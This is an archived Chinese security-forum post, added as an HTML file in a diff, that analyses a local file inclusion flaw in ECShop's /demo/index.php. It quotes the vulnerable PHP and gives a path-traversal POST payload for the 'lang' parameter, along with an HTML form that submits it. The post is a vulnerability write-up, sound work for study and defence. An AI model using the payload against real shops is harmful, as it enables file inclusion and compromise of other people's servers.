@@ -1,0 +1,190 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>ECShop网店系统最新版本地包含漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>ECShop网店系统最新版本地包含漏洞</h1>
+
+<div class="meta">
+
+作者：风之传说
+
+<br>
+
+发布时间：2013-06-08 23:49:23
+
+<br>
+
+浏览：9634
+
+&nbsp;&nbsp;
+
+评论：44
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">ECShop网店系统最新版本地包含漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-06-08 23:49:23</span>
+<span class="meta_comments"><a href="articles-23091.html#comments">44</a></span>
+                        <span class="meta_author"><a href="members-profile-5282.html" title="风之传说" rel="author" class="article-meta-data"><i class="fa fa-user"></i>风之传说</a></span>
+                        <span class="meta_eyes">9634</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">ECShop网店系统最新版本地包含漏洞<br>
+ <br>
+BY：风之传说<br>
+这个洞，其实我在2012年1月的时候看ecshop就分析出来过，当初由于感觉鸡肋就没怎么放出来。刚下了个官网最新版的，没想到还存在。<br>
+<br>
+Seay大牛的微博说，靠他的神器挖出一个漏洞，不知道是不是我找的这个，仔细看了下，他那个是GET提交的，应该不是我这个。话说也有好长时间没发文章了，我就发出来吧。<br>
+<br>
+漏洞文件在：/demo/index.php<div id="code0"><pre><code class="php"> if (!empty($_POST['lang'])) //如果不为空<br>
+{<br>
+$lang_charset = explode('_', $_POST['lang']); //_分割<br>
+$updater_lang = $lang_charset[0].'_'.$lang_charset[1]; <br>
+$ec_charset = $lang_charset[2]; //我们要控制的。<br>
+}<br>
+.<br>
+.<br>
+.<br>
+/* 加载升级程序所使用的语言包 */<br>
+$updater_lang_package_path = ROOT_PATH . 'demo/languages/' . $updater_lang . '_' . $ec_charset .'.php'; //成功进行控制<br>
+<br>
+if (file_exists($updater_lang_package_path))<br>
+{<br>
+include_once($updater_lang_package_path); //存在就包含。<br>
+$smarty-&gt;assign('lang', $_LANG);<br>
+}<br>
+else<br>
+{<br>
+die('Can\'t find language package!');<br>
+}</code></pre></div>为了方便测试，我在本地网站根目录下建立一个1.php<br>
+代码如下：<div id="code1"><pre><code class="php"> &lt;?php<br>
+Phpinfo();<br>
+?&gt;</code></pre></div>然后利用如下：<br>
+ <br>
+POST提交lang=123_123_1/../../../1&nbsp;&nbsp;成功包含 根目录下1.php<br>
+ <br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1306/1306082349a530b40f46517c18.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1306/1306082349a530b40f46517c18.jpg" class="size-full visible animated" width="480px"></a></div><br>
+ <br>
+由于本机，搭建环境出了个问题，这个是借别人的图。。应该为post提交，这个漏洞鸡肋之处在于，魔术引号，后面貌似不能%00。<br>
+<br>
+利用代码。保存为html。<div id="code2"><pre><code class="php"> &lt;html&gt;<br>
+<br>
+&lt;body&gt;<br>
+<br>
+<br>
+&lt;form action="http://127.0.0.1/demo/index.php" method="post"<br>
+enctype="multipart/form-data"&gt;<br>
+<br>
+&lt;input type="text" name="lang" /&gt;<br>
+<br>
+&lt;br /&gt;<br>
+<br>
+&lt;input type="submit" name="submit" value="Submit" /&gt;<br>
+<br>
+&lt;/form&gt;<br>
+<br>
+&lt;/body&gt;<br>
+<br>
+&lt;/html&gt;</code></pre></div>好了，分析到此结束。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/52/82_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5282.html"><span>风之传说</span></a><span class="posts">28篇文章</span><span class="posts">1890篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
